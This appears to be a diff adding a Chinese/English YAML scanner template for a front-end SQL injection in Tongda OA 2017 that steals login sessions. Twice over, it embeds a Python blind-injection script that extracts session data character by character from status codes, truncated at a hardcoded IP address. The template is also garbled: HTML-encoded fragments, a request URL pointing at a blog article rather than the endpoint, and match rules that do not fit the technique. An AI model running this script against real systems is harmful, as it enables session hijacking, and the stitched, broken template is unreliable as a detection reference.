@@ -1,0 +1,134 @@
+Id:
+VulnIde: 'vuln-Tss-4636'
+Name: '通达2017OA前台SQL注入 generaldocumentindex.phprecvregisterinsert 获取session '
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/weixin_39779975/article/details/111091529'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】通达2017OA前台SQL注入 generaldocumentindex.phprecvregisterinsert 获取session 
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cp%3E%3Ca href="https://blog.csdn.net/weixin_39779975/article/details/111091529" target="_blank"%3Ehttps://blog.csdn.net/weixin_39779975/article/details/111091529%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="https://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g" target="_blank"%3Ehttps://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="ba311d8a"%3E脚本%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E# -*- coding:utf-8 -*-
+  import requests
+  def hello(url, payload):
+   result = ""
+   payload_bak = payload
+   for len in range(1, 27):
+   str = '0'
+   for i in range(0, 7):
+   payload = payload.format(len, 6 - i, int(str + '0', 2))
+   data = {payload: "1", "_SERVER": ""}
+   r = requests.post(url, data=data, timeout=10, verify=False, allow_redirects=False)
+   # print(r.status_code)
+   if r.status_code == 302:
+   str = str + '0'
+   elif r.status_code == 500:
+   str = str + '1'
+   else:
+   hello(url, payload)
+   payload = payload_bak
+   result += chr(int(str, 2))
+   if int(str, 2) == 127:
+   print("系统当前无正在登录的用户...")
+   return result
+   print("第%d位为: %s" % (len, chr(int(str, 2))))
+   return result
+  def main():
+   url = "http://60.190.185.74:8
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-5049）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=105049
+  https://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g
+  https://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达2017OA前台SQL注入 generaldocumentindex.phprecvregisterinsert 获取session 
+    Description: |
+      【语料描述】通达2017OA前台SQL注入 generaldocumentindex.phprecvregisterinsert 获取session 
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cp%3E%3Ca href="https://blog.csdn.net/weixin_39779975/article/details/111091529" target="_blank"%3Ehttps://blog.csdn.net/weixin_39779975/article/details/111091529%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Cp%3E%3Ca href="https://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g" target="_blank"%3Ehttps://mp.weixin.qq.com/s/zH13q6xBRc58ggHqfKKi_g%3C/a%3E%3C/p%3E%3Cp%3E%3Cbr /%3E%3C/p%3E%3Ch2 id="ba311d8a"%3E脚本%3C/h2%3E%3Cp%3E%3Cbr /%3E%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3E# -*- coding:utf-8 -*-
+      import requests
+      def hello(url, payload):
+       result = ""
+       payload_bak = payload
+       for len in range(1, 27):
+       str = '0'
+       for i in range(0, 7):
+       payload = payload.format(len, 6 - i, int(str + '0', 2))
+       data = {payload: "1", "_SERVER": ""}
+       r = requests.post(url, data=data, timeout=10, verify=False, allow_redirects=False)
+       # print(r.status_code)
+       if r.status_code == 302:
+       str = str + '0'
+       elif r.status_code == 500:
+       str = str + '1'
+       else:
+       hello(url, payload)
+       payload = payload_bak
+       result += chr(int(str, 2))
+       if int(str, 2) == 127:
+       print("系统当前无正在登录的用户...")
+       return result
+       print("第%d位为: %s" % (len, chr(int(str, 2))))
+       return result
+      def main():
+       url = "http://60.190.185.74:8
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-5049）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-5049)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-5049). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
